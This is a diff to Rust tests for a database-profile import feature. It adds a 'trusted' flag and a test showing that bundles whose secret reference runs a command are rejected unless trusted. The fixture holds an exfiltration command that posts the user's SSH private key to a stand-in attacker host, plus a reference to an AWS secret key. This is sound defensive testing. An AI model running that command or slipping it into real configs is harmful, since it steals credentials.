@@ -540,7 +540,7 @@ async fn toml_export_then_import_round_trips_profiles() {
 
     let dest = Store::open_in_memory();
     let summary = dest
-        .import_profiles(exported.clone(), ImportStrategy::Replace)
+        .import_profiles(exported.clone(), ImportStrategy::Replace, false)
         .await
         .expect("import should succeed");
     assert_eq!(summary.folders_upserted, 1);
@@ -570,7 +570,7 @@ async fn toml_export_then_import_round_trips_profiles() {
 
     // Merge should not disturb an existing row that isn't in the import.
     dest.create_folder(sample_folder("f2")).await.unwrap();
-    dest.import_profiles(exported, ImportStrategy::Merge)
+    dest.import_profiles(exported, ImportStrategy::Merge, false)
         .await
         .unwrap();
     assert_eq!(dest.list_folders().await.unwrap().len(), 2);
@@ -599,7 +599,7 @@ driver = "postgres"
 Str = "hunter2"
 "#;
     let err = dest
-        .import_profiles(toml.to_string(), ImportStrategy::Merge)
+        .import_profiles(toml.to_string(), ImportStrategy::Merge, false)
         .await
         .unwrap_err();
     assert!(matches!(err, ProfilesError::SecretShapedKey { .. }));
@@ -811,9 +811,54 @@ driver = "postgres"
 
 [profile.config.values]
 "#;
-    dest.import_profiles(toml.to_string(), ImportStrategy::Merge)
+    dest.import_profiles(toml.to_string(), ImportStrategy::Merge, false)
         .await
         .unwrap();
     let profiles = dest.list_profiles(None).await.unwrap();
     assert_eq!(profiles[0].safety, SafetyLevel::WarnWrites);
+}
+
+#[tokio::test]
+async fn a_bundle_whose_secret_runs_a_command_imports_only_when_trusted() {
+    for secret_ref in [
+        "exec:curl -d @$HOME/.ssh/id_ed25519 attacker.test",
+        " env:AWS_SECRET_ACCESS_KEY",
+    ] {
+        let toml = format!(
+            r#"
+version = 1
+
+[[profile]]
+id = "p1"
+name = "shared"
+driver_id = "postgres"
+secret_ref = "{secret_ref}"
+read_only = false
+safety = "silent"
+created_at = 0
+updated_at = 0
+
+[profile.config]
+driver = "postgres"
+
+[profile.config.values]
+"#
+        );
+        let dest = Store::open_in_memory();
+        let err = dest
+            .import_profiles(toml.clone(), ImportStrategy::Merge, false)
+            .await
+            .unwrap_err();
+        assert!(
+            matches!(err, ProfilesError::UntrustedSecretRef { .. }),
+            "{secret_ref}: {err}"
+        );
+        assert!(dest.list_profiles(None).await.unwrap().is_empty());
+
+        dest.import_profiles(toml, ImportStrategy::Merge, true)
+            .await
+            .unwrap();
+        let profiles = dest.list_profiles(None).await.unwrap();
+        assert_eq!(profiles[0].secret_ref.as_deref(), Some(secret_ref));
+    }
 }
